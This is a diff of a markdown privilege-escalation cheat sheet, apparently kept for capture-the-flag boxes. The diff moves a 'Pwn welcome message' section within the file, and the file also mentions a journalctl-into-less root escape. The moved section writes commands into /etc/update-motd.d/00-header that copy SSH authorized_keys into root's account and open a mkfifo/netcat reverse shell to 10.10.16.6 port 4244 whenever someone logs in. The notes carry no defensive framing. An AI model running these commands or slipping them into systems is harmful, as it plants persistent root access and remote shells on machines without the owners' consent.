@@ -84,6 +84,12 @@ https://crontab-generator.org/
 
 https://crontab.guru/
 
+# Pwn welcome message
+```
+echo "cp /home/sysadmin/.ssh/authorized_keys /root/.ssh/" >> 00-header # /etc/update-motd.d/00-header
+echo "rm /tmp/g;mkfifo /tmp/g;cat /tmp/g|sh -i 2>&1|nc 10.10.16.6 4244 >/tmp/g" >> /etc/update-motd.d/00-header  # Seeing close the /g here
+```
+
 # www-data with ssh
 https://0xdf.gitlab.io/2020/06/23/htb-popcorn.html#priv-www-data--root
 
@@ -148,12 +154,6 @@ https://gtfobins.github.io/gtfobins/journalctl/
 The trick here is that `journalctrl` will output to stdout if it can fit onto the current page, but into less if it can’t. Since I’m running it with -n 5, that means only five lines come out, so I need to shrink my terminal to smaller than 5 lines, and I’ll get sent into less, still as root.
 
 Start with a small terminal or `stty rows 3`
-
-# Pwn welcome message
-```
-echo "cp /home/sysadmin/.ssh/authorized_keys /root/.ssh/" >> 00-header # /etc/update-motd.d/00-header
-echo "rm /tmp/g;mkfifo /tmp/g;cat /tmp/g|sh -i 2>&1|nc 10.10.16.6 4244 >/tmp/g" >> /etc/update-motd.d/00-header  # Seeing close the /g here
-```
 
 # Inside docker
 ```
